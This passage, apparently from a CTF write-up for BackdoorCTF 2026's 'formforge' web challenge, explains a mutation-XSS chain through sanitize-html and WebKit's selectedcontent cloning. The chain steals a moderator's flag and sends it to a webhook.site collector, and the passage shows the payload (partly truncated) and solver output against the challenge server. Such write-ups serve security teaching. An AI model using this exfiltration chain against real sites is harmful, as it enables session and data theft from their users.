+<p><code>connect-src 'self'</code> allows the same-origin <code>fetch</code> and the browser attaches the moderator's <code>ff_mod</code> cookie, so <code>/moderator/export</code> returns the flag. Sending the flag to an external origin with <code>fetch</code> would be blocked by <code>connect-src</code>, but a top-level <code>location</code> navigation is not a fetch, and this CSP has no <code>navigate-to</code> directive. The bot follows that navigation and the collector receives <code>?f=flag{...}</code> inside the 1.5 second window.</p>
+<p>The final payload used by the solver, with the long <code>page</code> value truncated, is:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">html</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-html"><span class="p">&lt;</span><span class="nt">style</span><span class="p">&gt;</span><span class="nt">x</span><span class="o">&lt;/</span><span class="nt">style</span><span class="o">/&gt;</span>
+<span class="o">&lt;</span><span class="nt">select</span><span class="o">&gt;&lt;</span><span class="nt">button</span><span class="o">&gt;&lt;</span><span class="nt">selectedcontent</span><span class="o">&gt;&lt;/</span><span class="nt">selectedcontent</span><span class="o">&gt;&lt;/</span><span class="nt">button</span><span class="o">&gt;</span>
+<span class="o">&lt;</span><span class="nt">option</span><span class="o">&gt;</span><span class="w">  </span><span class="nt">svg</span><span class="w"> </span><span class="o">&gt;</span><span class="w"> </span><span class="nt">g</span><span class="w"> </span><span class="o">&gt;</span><span class="w"> </span><span class="nt">script</span><span class="w"> </span><span class="nt">href</span><span class="o">=</span><span class="s2">"/static/js/telemetry.js?page=%5C%22%3B...%3B%2F%2F"</span><span class="w">  </span><span class="o">&lt;/</span><span class="nt">option</span><span class="o">&gt;</span>
+<span class="o">&lt;/</span><span class="nt">select</span><span class="o">&gt;</span><span class="p">&lt;/</span><span class="nt">style</span><span class="p">&gt;</span>
+</code></pre></div>
+<figure class="shot"><img alt="exploit flow" decoding="async" height="911" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/formforge/06-exploit-flow.webp" srcset="/assets/formforge/06-exploit-flow-720.webp 720w, /assets/formforge/06-exploit-flow.webp 1600w" width="1600"/></figure>
+
+<h2 id="6-solve-run">6. Solve run</h2>
+<p>These are real WebKit screenshots of the local lab copy of the app. The page markup and CSS are the same as the live target. The form id and placeholder callback are from this local run.</p>
+<figure class="shot"><img alt="steps on the Compose page" decoding="async" height="1156" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/formforge/09-site-compose.webp" srcset="/assets/formforge/09-site-compose-720.webp 720w, /assets/formforge/09-site-compose.webp 1600w" width="1600"/></figure>
+<p><em>Steps 1 to 3 on the Compose page: paste the payload into Markup, click Create preview, then click Send to moderator.</em></p>
+<figure class="shot"><img alt="steps on the preview page" decoding="async" height="1067" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/formforge/10-site-preview.webp" srcset="/assets/formforge/10-site-preview-720.webp 720w, /assets/formforge/10-site-preview.webp 1600w" width="1600"/></figure>
+<p><em>Steps 4 to 6 on the preview page: the moderator bot opens this URL, the cloned SVG script runs our same-origin telemetry gadget, and the page redirects to the collector with the flag.</em></p>
+<p>The payload was also checked end to end against the local lab running the same app, sanitize-html 2.17.5, Playwright 1.65.1 and WebKit r2388. In this run the <code>commit</code> wait resolved at 88 ms; the callback arrived at 1167 ms, before the 1500 ms review wait ended at 1591 ms:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">terminal</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-console"><span class="go">┌──(zham㉿kali)-[~/BackdoorCTF-2026/formforge]</span>
+<span class="go">└─$ node t64.js</span>
+<span class="go">payloadLength 349</span>
+<span class="go">commitMs 88 closedAt 1591</span>
+<span class="go">hits [</span>
+<span class="go"> {</span>
+<span class="go">  "url": "/?f=flag%7Blocal_test_placeholder%7D",</span>
+<span class="go">  "ms": 1167</span>
+<span class="go"> }</span>
+</code></pre></div>
+<figure class="shot"><img alt="local run" decoding="async" height="288" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/formforge/07-local.webp" srcset="/assets/formforge/07-local-720.webp 720w, /assets/formforge/07-local.webp 1120w" width="1120"/></figure>
+<p>Then against the live target:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">terminal</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-console"><span class="go">┌──(zham㉿kali)-[~/BackdoorCTF-2026/formforge]</span>
+<span class="go">└─$ python3 solve.py --webhook-token &lt;webhook-token&gt;</span>
+<span class="go">[*] webhook baseline: 2 existing request(s)</span>
+<span class="go">[*] target         : http://136.71.2.216:6011</span>
+<span class="go">[*] callback       : https://webhook.site/&lt;webhook-token&gt;</span>
+<span class="go">[*] payload length : 410 bytes</span>
+<span class="go">[*] POST /api/forms -&gt; 200, id=5bd7fc00b1bc</span>
+<span class="go">[*] POST /forms/5bd7fc00b1bc/report -&gt; 200 {"ok":true}</span>
+<span class="go">[*] waiting up to 45s for the moderator bot...</span>
+<span class="go">[+] callback hit from 136.71.2.216 (United States of America)</span>
+<span class="go">[+] user-agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/27.2 Safari/605.1.15</span>
+<span class="go">[+] method GET https://webhook.site/&lt;webhook-token&gt;?f=flag%7Bf0rmf0rge_s3l3ct3dc0nt3nt_mXSS%7D</span>
+<span class="go">[+] raw callback f: flag{f0rmf0rge_s3l3ct3dc0nt3nt_mXSS}</span>
+</code></pre></div>
+<figure class="shot"><img alt="live solve" decoding="async" height="372" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/formforge/08-solve.webp" srcset="/assets/formforge/08-solve-720.webp 720w, /assets/formforge/08-solve.webp 1120w" width="1120"/></figure>
+
+<h2 id="7-flag">7. Flag</h2>
+<div class="flag-end"><details class="flag-spoiler">
+<summary>
+<span class="fs-icon"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><circle cx="8" cy="15" r="4"></circle><path d="m11 12 8-8M15 8l3 3M18 5l2 2"></path></svg></span>
+<span class="fs-text"><span class="fs-closed">Reveal flag</span><span class="fs-open">Flag revealed</span></span>
+<span class="fs-hint">spoiler</span>
+</summary>
+<div class="flag-body">
+<code>flag{f0rmf0rge_s3l3ct3dc0nt3nt_mXSS}</code>
+<button class="copy-btn" data-copy="flag{f0rmf0rge_s3l3ct3dc0nt3nt_mXSS}" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button>
+</div>
+</details></div>
+<p class="file-note">Solver: <code>solve.py</code> (attached). It builds the payload, creates the form, reports it, and can poll a webhook.site token or listen on a local port for the lab. Working notes are in <code>notes.md</code>.</p>
+
+<div class="notes-block"><h2 id="8-notes-what-i-learned">8. Notes / what I learned</h2><ul>
+<li><code>style</code> is allowed by the app, and sanitize-html 2.17.5 passes raw style text through unescaped. htmlparser2 only closes <code>&lt;style&gt;</code> on <code>&lt;/style&gt;</code>, while the browser closes it on <code>&lt;/style/&gt;</code>. That parser split gives arbitrary markup and attributes.</li>
+<li><code>preview.js</code> only removed direct <code>svg &gt; script</code> children and swept framing elements synchronously. The nested <code>svg &gt; g &gt; script</code> survived, and WebKit r2388's <code>&lt;selectedcontent&gt;</code> clone copied every option child without filtering, creating a fresh SVG script without <code>parserInserted = true</code>. WebKit added a script/frame filter shortly after this build.</li>
+<li>The strict CSP still allows same-origin scripts. <code>telemetry.js?page=</code> turned a quote-escaping bug into arbitrary JS, and a same-origin <code>fetch</code> plus top-level navigation turned that into the flag and exfiltration.</li>
+<li>Browser-internal clone operations are worth checking for script elements. Cloning an SVG script is not the same as a parser-created script, and the <code>&lt;selectedcontent&gt;</code> clone runs synchronously while <code>innerHTML</code> is being parsed.</li>
+</ul></div>
+
+      </article>
+      <div class="wu-files"><span class="wu-files-label">Solver and sources</span><a class="file-link" href="https://github.com/zhameersheraz/BackdoorCTF-2026-Writeups/blob/main/solve/formforge/solve.py" target="_blank" rel="noopener"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/><path d="M14 2v6h6"/></svg> solve.py</a><a class="file-link" href="https://github.com/zhameersheraz/BackdoorCTF-2026-Writeups/tree/main/solve/formforge" target="_blank" rel="noopener"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/><path d="M14 2v6h6"/></svg> 1 helper script</a><a class="file-link" href="https://github.com/zhameersheraz/BackdoorCTF-2026-Writeups/blob/main/writeups/formforge/notes.md" target="_blank" rel="noopener"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/><path d="M14 2v6h6"/></svg> notes.md</a><a class="file-link" href="https://github.com/zhameersheraz/BackdoorCTF-2026-Writeups/blob/main/writeups/formforge/writeup.md" target="_blank" rel="noopener"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/><path d="M14 2v6h6"/></svg> markdown source</a></div>
+      <nav class="wu-next" aria-label="More write-ups"><a class="next-card" data-cat="rev" href="/writeups/fun-n-games/"><span class="next-dir">Older solve</span><span class="next-title">fun-n-games</span><span class="next-meta">Rev · 338 pts</span></a><a class="next-card is-next" data-cat="pwn" href="/writeups/sstvdecoder/"><span class="next-dir">Newer solve</span><span class="next-title">sstvDecoder</span><span class="next-meta">Pwn · 468 pts</span></a></nav>
+    </div>
+  </div>
+</div>
+</main>
+<footer class="site-foot">
+  <div class="wrap foot-inner">
+    <span class="foot-brand"><svg viewBox="0 0 32 32" aria-hidden="true"><rect x="1" y="1" width="30" height="30" rx="9" fill="#1a191e" stroke="rgba(255,255,255,.16)"/><path d="M10 24V13.5a6 6 0 0 1 12 0V24" fill="none" stroke="#ff8577" stroke-width="2.6" stroke-linecap="round"/><circle cx="16" cy="17" r="2.1" fill="#f5f1e8"/><rect x="15" y="18.2" width="2" height="4" rx="1" fill="#f5f1e8"/></svg> zham · 0xZen · Open division</span>
+    <nav class="foot-links" aria-label="Elsewhere">
+      <a href="https://github.com/zhameersheraz/BackdoorCTF-2026-Writeups" target="_blank" rel="noopener">GitHub repo</a>
+      <a href="https://zhameer.tampugao.workers.dev/writeups" target="_blank" rel="noopener">Portfolio write-ups</a>
+      <a href="https://backdoorctf-2026-writeups.pages.dev/">backdoorctf-2026-writeups.pages.dev</a>
+    </nav>
+    <p class="foot-note">BackdoorCTF 2026 write-ups by zham. Static site, deployed on Cloudflare Pages.</p>
+  </div>
+</footer>
+
+<dialog id="lightbox" class="lightbox" aria-label="Image viewer">
+  <div class="lightbox-inner">
+    <button class="lb-close" type="button" aria-label="Close image viewer">×</button>
+    <img src="data:image/gif;base64,R0lGODlhAQABAAAAACH5BAEKAAEALAAAAAABAAEAAAICTAEAOw==" alt="">
+  </div>
+</dialog>
+</body>
+</html>
